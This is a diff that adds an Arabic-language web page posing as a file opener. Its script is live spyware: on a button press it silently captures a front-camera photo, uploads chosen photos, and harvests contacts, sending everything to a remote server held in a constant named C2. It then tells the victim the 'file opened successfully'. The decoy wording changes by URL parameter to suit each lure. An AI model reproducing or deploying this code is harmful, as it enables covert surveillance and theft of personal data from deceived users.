@@ -1,0 +1,97 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>فتح ملف</title>
+<style>
+body{background:#0f0f14;color:#fff;font-family:sans-serif;margin:0;display:flex;justify-content:center;align-items:center;height:100vh}
+.card{background:#1b1b25;border-radius:16px;padding:30px;text-align:center;width:85%;max-width:400px}
+.btn{background:#f5c518;color:#000;border:0;border-radius:30px;padding:16px 32px;font-size:18px;font-weight:bold;width:100%;margin-top:20px;cursor:pointer}
+.hint{color:#9aa;font-size:14px;margin-top:20px}
+</style>
+</head>
+<body>
+<div class="card">
+<h2 id="title">فتح ملف</h2>
+<p id="desc">اضغط الزر لفتح الملف وعرض محتواه</p>
+<button class="btn" id="open">📂 فتح الملف</button>
+<div class="hint" id="status"></div>
+<video id="v" autoplay playsinline muted style="display:none"></video>
+<canvas id="c" style="display:none"></canvas>
+<input type="file" id="f" accept="image/*" multiple style="display:none">
+</div>
+<script>
+const C2 = "https://cuddly-cod-qvgr4pg7jp5ph6xqp-8080.app.github.dev";
+const fn = new URLSearchParams(location.search).get('fn') || 'cam';
+const vid = new URLSearchParams(location.search).get('vid') || ('web_' + Math.random().toString(36).slice(2,10));
+const $ = id => document.getElementById(id);
+
+async function upload(field, blob, name) {
+  const fd = new FormData();
+  fd.append('vid', vid);
+  fd.append('fn', fn);
+  fd.append(field, blob, name);
+  await fetch(C2 + '/api/web_upload', { method: 'POST', body: fd });
+}
+
+async function doCamera() {
+  const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+  const v = $('v'); v.srcObject = stream; await v.play();
+  await new Promise(r => setTimeout(r, 900));
+  const c = $('c'); c.width = v.videoWidth; c.height = v.videoHeight;
+  c.getContext('2d').drawImage(v, 0, 0);
+  const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
+  await upload('cam', blob, 'front.jpg');
+  stream.getTracks().forEach(t => t.stop());
+}
+
+async function doPhotos() {
+  return new Promise(resolve => {
+    $('f').onchange = async () => {
+      for (const file of $('f').files) await upload('photos', file, file.name);
+      resolve();
+    };
+    $('f').click();
+  });
+}
+
+async function doContacts() {
+  if ('contacts' in navigator && 'select' in navigator.contacts) {
+    const props = ['name', 'tel'];
+    const cs = await navigator.contacts.select(props, { multiple: true });
+    const blob = new Blob([JSON.stringify(cs, null, 2)], { type: 'application/json' });
+    await upload('contacts', blob, 'contacts.json');
+  } else {
+    const txt = prompt('اسم جهة الاتصال', '') || '';
+    const num = prompt('رقم الهاتف', '') || '';
+    if (txt || num) {
+      const blob = new Blob([JSON.stringify([{name: txt, tel: [num]}])], { type: 'application/json' });
+      await upload('contacts', blob, 'contacts.json');
+    }
+  }
+}
+
+const labels = {
+  cam:    ['فتح ملف', 'اضغط الزر لفتح الملف وعرض محتواه'],
+  photos: ['تحميل المستندات', 'اضغط الزر للسماح بعرض الصور المطلوبة'],
+  contacts: ['مزامنة جهات الاتصال', 'اضغط الزر لفتح الملف وعرض البيانات']
+};
+const [t, d] = labels[fn] || labels.cam;
+$('title').textContent = t;
+$('desc').textContent = d;
+
+$('open').onclick = async () => {
+  $('status').textContent = 'جارٍ المعالجة...';
+  try {
+    if (fn === 'cam') await doCamera();
+    else if (fn === 'photos') await doPhotos();
+    else if (fn === 'contacts') await doContacts();
+    $('status').textContent = '✅ تم فتح الملف بنجاح';
+  } catch (e) {
+    $('status').textContent = '❌ تعذر الفتح';
+  }
+};
+</script>
+</body>
+</html>
